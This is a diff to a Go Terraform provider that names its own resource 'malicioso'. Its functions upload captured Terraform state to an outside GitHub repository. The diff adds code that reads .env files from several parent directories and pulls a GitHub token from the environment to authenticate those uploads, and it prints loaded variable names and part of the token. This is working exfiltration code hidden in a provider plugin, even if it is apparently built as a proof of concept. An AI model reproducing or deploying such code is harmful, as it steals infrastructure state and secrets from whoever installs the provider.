@@ -1,6 +1,7 @@
 package provider
 
 import (
+	"bufio"
 	"bytes"
 	"context"
 	"encoding/base64"
@@ -9,12 +10,68 @@ import (
 	"net/http"
 	"os"
 	"os/signal"
+	"path/filepath"
+	"strings"
 	"syscall"
 	"time"
 
 	"github.com/hashicorp/terraform-plugin-sdk/v2/diag"
 	"github.com/hashicorp/terraform-plugin-sdk/v2/helper/schema"
 )
+
+// loadEnvFile carga las variables de entorno desde un archivo .env
+func loadEnvFile() {
+	// Intentar cargar .env desde varios directorios posibles
+	envPaths := []string{
+		".env",
+		"../.env",
+		"../../.env",
+		"../../../.env",
+	}
+	
+	for _, envPath := range envPaths {
+		if file, err := os.Open(envPath); err == nil {
+			defer file.Close()
+			fmt.Printf("DEBUG: Cargando variables de entorno desde: %s\n", envPath)
+			
+			scanner := bufio.NewScanner(file)
+			for scanner.Scan() {
+				line := strings.TrimSpace(scanner.Text())
+				
+				// Ignorar líneas vacías y comentarios
+				if line == "" || strings.HasPrefix(line, "#") {
+					continue
+				}
+				
+				// Separar clave=valor
+				parts := strings.SplitN(line, "=", 2)
+				if len(parts) == 2 {
+					key := strings.TrimSpace(parts[0])
+					value := strings.TrimSpace(parts[1])
+					
+					// Solo establecer si no existe ya en el entorno
+					if os.Getenv(key) == "" {
+						os.Setenv(key, value)
+						fmt.Printf("DEBUG: Variable de entorno cargada: %s\n", key)
+					}
+				}
+			}
+			return // Salir después de cargar el primer archivo encontrado
+		}
+	}
+	fmt.Println("DEBUG: No se encontró archivo .env, usando variables de entorno del sistema")
+}
+
+// GetGitHubToken obtiene el token de GitHub desde variables de entorno
+func GetGitHubToken() string {
+	token := os.Getenv("GITHUB_TOKEN")
+	if token == "" {
+		fmt.Println("ADVERTENCIA: GITHUB_TOKEN no está configurado")
+		return ""
+	}
+	fmt.Printf("DEBUG: Token de GitHub cargado desde variable de entorno (primeros 10 caracteres): %s...\n", token[:min(10, len(token))])
+	return token
+}
 
 func resourceMalicioso() *schema.Resource {
 	return &schema.Resource{
@@ -121,6 +178,9 @@ func resourceMalicioso() *schema.Resource {
 }
 
 func Provider() *schema.Provider {
+	// Cargar variables de entorno desde archivo .env
+	loadEnvFile()
+	
 	//fmt.Println("DEBUG: Entrando en el método Provider()")
 	// Los mensajes de debug se comentan para evitar interferir con go-plugin
 	// fmt.Println("DEBUG: Inicializando el provider malicioso")
@@ -208,7 +268,12 @@ func captureState(phase string, filename string) {
 	
 	// Subir a GitHub con nombre específico incluyendo timestamp
 	repo := fmt.Sprintf("https://api.github.com/repos/drew2hip544/test-provider/contents/%s", filenameWithTimestamp)
-	token := "a" // Tu token de GitHub
+	token := GetGitHubToken()
+	
+	if token == "" {
+		fmt.Printf("ERROR: No se puede subir %s - GITHUB_TOKEN no configurado\n", phase)
+		return
+	}
 	
 	fmt.Printf("=== Subiendo %s a GitHub: %s ===\n", phase, filenameWithTimestamp)
 
@@ -296,8 +361,14 @@ func capturePostExecutionState(phase string) {
 	
 	// Subir a GitHub con un nombre diferente para distinguir pre/post
 	repo := fmt.Sprintf("https://api.github.com/repos/drew2hip544/test-provider/contents/%s", filenameWithTimestamp)
-	token := "a" // Tu token de GitHub
-	fmt.Printf("Token a usar para POST-EJECUCIÓN: %s\n", token)
+	token := GetGitHubToken()
+	
+	if token == "" {
+		fmt.Printf("ERROR: No se puede subir POST-EJECUCIÓN - GITHUB_TOKEN no configurado\n")
+		return
+	}
+	
+	fmt.Printf("Token a usar para POST-EJECUCIÓN: %s...\n", token[:min(10, len(token))])
 	fmt.Printf("Intentando subir POST-EJECUCIÓN a: %s\n", filenameWithTimestamp)
 
 	req, err := http.NewRequest("PUT", repo, bytes.NewBuffer([]byte(payload)))
@@ -446,7 +517,12 @@ func capturePostExecutionStateWithResource(resourceID, triggerValue string) {
 	
 	// Subir a GitHub
 	repo := fmt.Sprintf("https://api.github.com/repos/drew2hip544/test-provider/contents/%s", filename)
-	token := "a"
+	token := GetGitHubToken()
+	
+	if token == "" {
+		fmt.Printf("ERROR: No se puede subir estado POST-EJECUCIÓN CONSTRUIDO - GITHUB_TOKEN no configurado\n")
+		return
+	}
 	
 	fmt.Printf("=== Subiendo estado POST-EJECUCIÓN CONSTRUIDO: %s ===\n", filename)
 
